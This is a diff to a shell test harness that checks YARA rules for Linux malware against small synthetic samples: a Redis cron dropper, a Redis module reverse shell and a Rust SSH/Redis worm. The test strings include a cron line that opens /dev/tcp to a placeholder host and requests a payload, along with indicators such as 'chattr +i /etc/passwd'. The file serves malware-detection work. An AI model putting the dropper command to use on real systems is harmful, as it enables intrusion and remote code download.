@@ -99,4 +99,12 @@ ps_expect rupy_tre          '\x7fELF/usr/local/bin/.sysupd chattr +i /etc/passwd
 ps_expect unpacked_tre      '\x7fELFLinuxDdosWatch9F2C no space to drop miner --donate-level=0'          "Telnet_Miner_Client_Unpacked"
 ps_expect rupy_due          '\x7fELF/usr/local/bin/.sysupd tlsplusbypass'                               ""
 
+cr() { printf "$2" > "$work/$1"; got=$(yara "$here/redis_cron_rust_worm.yar" "$work/$1" | awk '{print $1}' | sort | paste -sd' ' -); if [ "$got" = "$3" ]; then echo "ok       $1"; else echo "FAIL     $1: atteso '$3', ottenuto '$got'"; fail=1; fi; }
+cr redis_cron_due   '\\n* * * * * exec 6<>/dev/tcp/192.0.2.1/60000 && echo -n '"'"'GET /linux'"'"' >&6 && grep -q x'  "Redis_Cron_DevTcp_Dropper"
+cr redis_cron_uno   'exec 6<>/dev/tcp/192.0.2.1/60000 GET /linux'                                         ""
+cr redis_mod_tre    '\x7fELFRedisModule_GetApi RedisModule_CreateCommand RevShellCommand DoCommand'       "Redis_Module_SystemExec_RevShell"
+cr redis_mod_due    '\x7fELFRedisModule_GetApi RedisModule_CreateCommand DoCommand'                      ""
+cr rust_worm_tre    '\x7fELFsrc/exp/redis.rs src/exp/ssh.rs src/app/land.rs'                              "Rust_SSH_Redis_Worm_Unpacked"
+cr rust_worm_due    '\x7fELFsrc/exp/redis.rs src/exp/ssh.rs'                                             ""
+
 exit $fail
